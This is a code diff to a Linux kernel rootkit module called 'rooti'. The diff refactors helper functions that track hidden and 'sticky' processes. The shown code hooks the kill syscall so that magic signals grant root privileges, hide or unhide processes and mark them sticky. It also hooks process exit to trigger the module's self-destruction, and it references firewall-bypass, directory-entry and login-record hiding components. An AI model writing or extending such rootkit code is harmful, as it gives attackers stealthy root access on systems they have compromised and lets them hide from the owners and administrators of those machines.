@@ -15,6 +15,7 @@
 #include "capabilities/privilege.h"
 #include "capabilities/unloading.h"
 #include "capabilities/fw_bypass.h"
+#include "capabilities/hiding/proc.h"
 #include "capabilities/hiding/dentry.h"
 #include "capabilities/hiding/login.h"
 #include "hooking.h"
@@ -47,6 +48,8 @@ enum rooti_signal {
 
 struct inode *utmp_inode;
 struct inode *proc_inode;
+
+static LIST_HEAD(rooti_sticky_pids);
 
 static asmlinkage long (*orig_kill)(const struct pt_regs *regs);
 static asmlinkage long (*orig_pread64)(const struct pt_regs *regs);
@@ -83,14 +86,14 @@ static asmlinkage long hook_kill(const struct pt_regs *regs)
     case ROOTI_SIG_PROC_PE:
         return rooti_elevate_privilege();
     case ROOTI_SIG_PROC_HIDE:
-        return rooti_pid_list_add(current->pid, &rooti_hidden_pids);
+        return rooti_pid_add(&rooti_hidden_pids, current->pid);
     case ROOTI_SIG_PROC_UNHIDE:
-        rooti_pid_list_del(current->pid, &rooti_hidden_pids);
+        rooti_pid_delete(&rooti_hidden_pids, current->pid);
         return 0;
     case ROOTI_SIG_PROC_STICK:
-        return rooti_pid_list_add(current->pid, &rooti_sticky_pids);
+        return rooti_pid_add(&rooti_sticky_pids, current->pid);
     case ROOTI_SIG_PROC_UNSTICK:
-        rooti_pid_list_del(current->pid, &rooti_sticky_pids);
+        rooti_pid_delete(&rooti_sticky_pids, current->pid);
         return 0;
     default:
         return orig_kill(regs);
@@ -324,9 +327,9 @@ out_file_from_fd:
 // Should really be flagged as noreturn but that raises an objtool warning
 static void hook_do_exit(long code)
 {
-    bool should_unload = rooti_pid_list_contains(current->pid, &rooti_sticky_pids);
-    rooti_pid_list_del(current->pid, &rooti_hidden_pids);
-    rooti_pid_list_del(current->pid, &rooti_sticky_pids);
+    bool should_unload = rooti_pid_present(&rooti_sticky_pids, current->pid);
+    rooti_pid_delete(&rooti_hidden_pids, current->pid);
+    rooti_pid_delete(&rooti_sticky_pids, current->pid);
 
     if (should_unload)
         rooti_self_destruct();
@@ -524,8 +527,8 @@ static void __exit rooti_exit(void)
     rooti_uninstall_fw_bypass_hooks();
 
     // Release any remaining records
-    rooti_pid_list_clear(&rooti_hidden_pids);
-    rooti_pid_list_clear(&rooti_sticky_pids);
+    rooti_pid_clear(&rooti_hidden_pids);
+    rooti_pid_clear(&rooti_sticky_pids);
 
     ROOTI_DEBUG("exit");
 }
